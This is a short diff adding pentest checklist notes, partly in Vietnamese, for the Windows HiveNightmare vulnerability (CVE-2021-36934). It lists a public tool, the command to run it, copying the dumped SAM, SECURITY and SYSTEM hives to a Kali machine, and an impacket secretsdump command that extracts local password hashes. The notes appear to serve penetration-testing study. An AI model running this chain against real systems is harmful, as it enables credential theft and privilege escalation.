@@ -1,0 +1,5 @@
+- HiveNightmare - CVE-2021-36934
+	- [ ] https://github.com/GossiTheDog/HiveNightmare
+	- [ ] `.\HiveNightmare.exe`
+	- [ ] `copy SAM-haxx, SECURITY-haxx, SYSTEM-haxx về máy kali`
+	- [ ] `impacket-secretsdump-sam SAM-haxx -system SYSTEM-haxx -security SECURITY-haxx LOCAL`
